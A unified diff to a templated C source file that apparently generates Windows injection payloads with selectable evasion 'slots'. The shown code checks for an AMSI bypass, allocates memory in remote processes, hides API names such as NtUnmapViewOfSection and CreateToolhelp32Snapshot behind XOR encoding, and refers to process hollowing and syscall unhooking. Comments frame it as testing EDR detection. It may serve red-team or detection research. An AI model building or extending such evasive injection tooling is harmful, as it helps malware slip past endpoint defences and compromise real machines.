@@ -190,8 +190,9 @@ static inline BOOL verify_amsi_bypass(void) {
     return (hr == S_OK) || ((ULONG)hr == 0x80070057UL);
 }
 
-{% if slot_1 == "SLOT_1_00_raw" %}
-// Baseline Mode: Intentionally use direct Win32 imports to test EDR static heuristic catching
+{% if slot_1 in ["SLOT_1_00_raw", "SLOT_1_01"] %}
+// Baseline Mode (SLOT_1_00_raw & SLOT_1_01): Intentionally use direct Win32 imports
+// to test EDR static heuristic catching — IAT lộ rõ injection APIs.
 static inline LPVOID default_alloc_buffer(HANDLE hProcess, SIZE_T size, DWORD protect) {
     return VirtualAllocEx(hProcess, NULL, size, MEM_COMMIT | MEM_RESERVE, protect);
 }
@@ -313,6 +314,10 @@ void init_payload_context(PayloadContext* ctx) {
 
     // NT native primitives - default resolved from ntdll (encoded, no plaintext).
     // Slot 3 (syscall/unhooking) may override these pointers later.
+    // Baseline configs (SLOT_1_00_raw/SLOT_1_01) không cần NT primitives trừ khi
+    // slot_3 syscall hoặc slot_4 hollowing dùng tới -> bỏ qua resolve để IAT sạch hơn.
+    {% set needs_nt_primitives = not (slot_1 in ["SLOT_1_00_raw", "SLOT_1_01"] and slot_3 not in ["SLOT_3_01", "SLOT_3_02"] and slot_4 != "SLOT_4_02") %}
+    {% if needs_nt_primitives %}
     {
         const unsigned char enc_ntdll2[] = { 0x35, 0x2f, 0x3f, 0x37, 0x37, 0x75, 0x3f, 0x37, 0x37 }; // ntdll.dll
         const unsigned char enc_ntuvs[]  = { 0x15, 0x2f, 0x0e, 0x35, 0x36, 0x3a, 0x2b, 0x0d, 0x32, 0x3e, 0x2c, 0x14, 0x3d, 0x08, 0x3e, 0x38, 0x2f, 0x32, 0x34, 0x35 }; // NtUnmapViewOfSection
@@ -321,6 +326,10 @@ void init_payload_context(PayloadContext* ctx) {
         ctx->nt_unmap_view = hNt ? (fn_nt_unmap_view)resolve_api_from_module(hNt, enc_ntuvs, sizeof(enc_ntuvs)) : NULL;
         ctx->nt_query_info_process = hNt ? (fn_nt_query_info_process)resolve_api_from_module(hNt, enc_ntqip2, sizeof(enc_ntqip2)) : NULL;
     }
+    {% else %}
+    ctx->nt_unmap_view = NULL;
+    ctx->nt_query_info_process = NULL;
+    {% endif %}
 
     ctx->stage_2_ok = false;
     ctx->stage_3_ok = false;
@@ -396,12 +405,19 @@ static int      g_toolhelp_resolved = 0;
 static void resolve_toolhelp(void) {
     if (g_toolhelp_resolved) return;
     g_toolhelp_resolved = 1;
+{% if slot_1 in ["SLOT_1_00_raw", "SLOT_1_01"] %}
+    // Baseline: bind trực tiếp Win32 IAT — không XOR hide API name.
+    g_fn_ct32s = (pfn_ct32s)CreateToolhelp32Snapshot;
+    g_fn_p32f  = (pfn_p32f)Process32First;
+    g_fn_p32n  = (pfn_p32n)Process32Next;
+{% else %}
     const unsigned char enc_ct[] = { 0x18, 0x29, 0x3e, 0x3a, 0x2f, 0x3e, 0x0f, 0x34, 0x34, 0x37, 0x33, 0x3e, 0x37, 0x2b, 0x68, 0x69, 0x08, 0x35, 0x3a, 0x2b, 0x28, 0x33, 0x34, 0x2f }; // CreateToolhelp32Snapshot
     const unsigned char enc_p32f[] = { 0x0b, 0x29, 0x34, 0x38, 0x3e, 0x28, 0x28, 0x68, 0x69, 0x1d, 0x32, 0x29, 0x28, 0x2f }; // Process32First
     const unsigned char enc_p32n[] = { 0x0b, 0x29, 0x34, 0x38, 0x3e, 0x28, 0x28, 0x68, 0x69, 0x15, 0x3e, 0x23, 0x2f }; // Process32Next
     g_fn_ct32s = (pfn_ct32s)resolve_core_api(enc_ct, sizeof(enc_ct));
     g_fn_p32f  = (pfn_p32f)resolve_core_api(enc_p32f, sizeof(enc_p32f));
     g_fn_p32n  = (pfn_p32n)resolve_core_api(enc_p32n, sizeof(enc_p32n));
+{% endif %}
 }
 
 // Get process ID by name (used by multiple Slot 4 tactics)
